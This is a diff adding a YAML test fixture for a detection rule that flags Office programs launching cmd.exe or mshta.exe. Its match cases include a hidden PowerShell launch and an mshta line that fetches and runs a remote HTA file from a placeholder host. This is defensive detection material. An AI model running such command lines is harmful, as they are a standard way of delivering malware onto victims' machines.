@@ -1,0 +1,14 @@
+match:
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+  Image: C:\Windows\System32\cmd.exe
+  CommandLine: cmd /c powershell -w hidden ...
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+  Image: C:\Windows\System32\mshta.exe
+  CommandLine: mshta http://example.com/x.hta
+no_match:
+- ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+  Image: C:\Program Files\Microsoft Office\root\Office16\MSOSYNC.EXE
+  CommandLine: msosync
+- ParentImage: C:\Windows\explorer.exe
+  Image: C:\Windows\System32\cmd.exe
+  CommandLine: cmd
